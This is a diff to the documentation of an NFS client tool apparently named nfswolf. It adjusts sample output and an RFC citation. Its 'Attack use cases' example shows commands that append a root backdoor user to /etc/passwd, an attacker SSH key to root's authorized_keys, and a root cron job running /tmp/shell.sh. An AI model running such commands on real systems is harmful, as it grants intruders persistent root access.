@@ -187,13 +187,13 @@ Text data supports echo-style escape sequences: `\n` (newline), `\t` (tab), `\r`
 ??? example "Attack use cases"
     ```
     nfswolf> append /etc/passwd "backdoor:x:0:0::/root:/bin/bash\n"
-    appended 33 bytes (new size: 1237)
+    appended 32 bytes at offset 1205 (new size 1237)
 
     nfswolf> append /root/.ssh/authorized_keys "ssh-ed25519 AAAA... attacker\n"
-    appended 82 bytes (new size: 663)
+    appended 82 bytes at offset 581 (new size 663)
 
     nfswolf> append /etc/crontab "* * * * * root /tmp/shell.sh\n"
-    appended 30 bytes (new size: 892)
+    appended 29 bytes at offset 863 (new size 892)
     ```
 
 ## Links
@@ -208,7 +208,7 @@ symlink <target> <linkname>
 
 ### link :material-pencil:
 
-Create a hard link (NFSv3 LINK per RFC 1813 S3.3.15, NFSv2 LINK per RFC 1094 S2.2.12). Both entries must be on the same filesystem.
+Create a hard link (NFSv3 LINK per RFC 1813 S3.3.15, NFSv2 LINK per RFC 1094 S2.2.13). Both entries must be on the same filesystem.
 
 ```
 link <existing> <linkname>
